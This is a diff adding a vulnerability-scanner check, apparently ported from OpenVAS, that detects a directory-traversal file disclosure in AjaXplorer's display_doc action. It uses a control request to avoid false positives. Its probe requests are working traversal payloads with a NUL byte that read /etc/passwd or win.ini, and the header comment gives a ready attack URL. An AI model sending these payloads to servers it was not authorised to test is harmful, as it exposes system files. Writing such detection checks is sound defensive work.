@@ -1,0 +1,119 @@
+# AjaXplorer <= 4.0.1 — local file disclosure through the display_doc action (no CVE)
+#
+# index.php?get_action=display_doc&doc_file=../../../etc/passwd%00 returns the named file, so local files are output.
+#
+# Detection (QoD 75, category file-read): index.php in the web root or /ajaxplorer must answer HTTP 200 and mention
+# AjaXplorer. A verbatim HTTP/1.0 GET (tcp_connect, so ../ and %00 go out untouched) asks for the display_doc action
+# with doc_file climbing to /etc/passwd (or windows/win.ini) and the reply must hold root:...:0:0 (or [fonts]).
+# Control: the same request for an absent file must NOT, so a server that answers every request with a file is not
+# reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_ajaxplorer_51960.nasl (GPL-2.0-only).
+# Improvement: AjaXplorer landing check and absent-file control request.
+uid: ad4caca4-9778-468e-8681-1fe6559707dd
+name: "AjaXplorer display_doc local file disclosure"
+description: |
+  The display_doc action of AjaXplorer 4.0.1 and earlier returns the file named in the doc_file request parameter
+  without restricting it, so a remote attacker can read local files of the server with directory traversal
+  sequences and a NUL byte.
+
+  The test checks that index.php answers and is an AjaXplorer page, requests the display_doc action with a doc_file
+  that climbs to /etc/passwd (or win.ini) and reports the server when the file content comes back, while the same
+  request for an absent file returns none. Only a world-readable file is read; nothing is changed on the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [ajaxplorer, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "noctis-absent-" + rand_hex(5) }
+    store_as: g
+
+  - id: init-h
+    action: set_var
+    var_name: h
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/ajaxplorer"]
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-w
+    action: set_var
+    var_name: w
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: h
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php?get_action=display_doc&doc_file=../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && (h.banner.starts_with(\"HTTP/1.0 200\") || h.banner.starts_with(\"HTTP/1.1 200\")) && h.banner.contains(\"jaxplorer\")"
+    timeout_secs: 10
+    store_as: p
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php?get_action=display_doc&doc_file=../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && !(type_of(p.banner) == \"string\" && egrep(\"root:[^:]*:0:0\", p.banner) != \"\")"
+    timeout_secs: 10
+    store_as: w
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php?get_action=display_doc&doc_file=../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/{{g.ab}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let wb = if type_of(w.banner) == "string" { w.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let pre = "root:[^:]*:0:0";
+      let hit_p = pb.starts_with("HTTP/1.") && egrep(pre, pb) != "";
+      let hit_w = wb.starts_with("HTTP/1.") && wb.contains("[fonts]");
+      let ctl_dirty = egrep(pre, cb) != "" || cb.contains("[fonts]");
+      #{ hit: (hit_p || hit_w) && c.connected == true && !ctl_dirty, file: if hit_p { "/etc/passwd" } else { "win.ini" } }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "AjaXplorer display_doc local file disclosure"
+        description: "the display_doc action returned a local file selected with directory traversal and a NUL byte through the doc_file parameter, while the same request for an absent file returned none."
+        remediation: "Update AjaXplorer to a release that validates the doc_file parameter, and keep PHP from accepting NUL bytes in paths."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/index.php?get_action=display_doc&doc_file=<traversal to {{res.file}}> returned the file content"
+      stop: true
